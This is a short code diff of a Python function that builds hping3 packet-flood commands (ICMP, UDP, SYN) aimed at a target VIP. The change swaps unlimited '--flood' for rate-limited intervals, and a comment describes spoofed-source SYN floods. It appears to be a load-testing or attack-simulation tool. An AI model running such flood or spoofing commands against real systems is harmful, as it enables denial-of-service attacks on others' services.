@@ -46,7 +46,7 @@ def command(kind, vip, iota, capacity_mbps, victims, tools, body=None):
     # use: ["hping3", "--icmp", "-d", str(VOLUMETRIC_BYTES),
     #       "-i", f"u{int(1e6 / rate['pps'])}", vip]
     if kind == "ICMP":
-        return ["hping3", "--icmp", "--flood", "-d", str(VOLUMETRIC_BYTES), vip]
+        return ["hping3", "--icmp", "-d", str(VOLUMETRIC_BYTES), "-i", f"u{int(1e6 / rate['pps'])}", vip]
 
     # SYN: --flood + --rand-source (falsifica origem, dificulta bloqueio).
     # Para manter taxa controlada: troque "--flood" por "-i", f"u{int(1e6 / rate['pps'])}".
@@ -55,7 +55,7 @@ def command(kind, vip, iota, capacity_mbps, victims, tools, body=None):
 
     # UDP: --flood no lugar de -i controlado.
     if kind == "UDP":
-        return ["hping3", "--udp", "--flood", "-p", "80", "-d", str(VOLUMETRIC_BYTES), vip]
+        return ["hping3", "--udp", "-p", "80", "-d", str(VOLUMETRIC_BYTES), "-i", f"u{int(1e6 / rate['pps'])}", vip]
 
     n = str(rate["connections"])
 
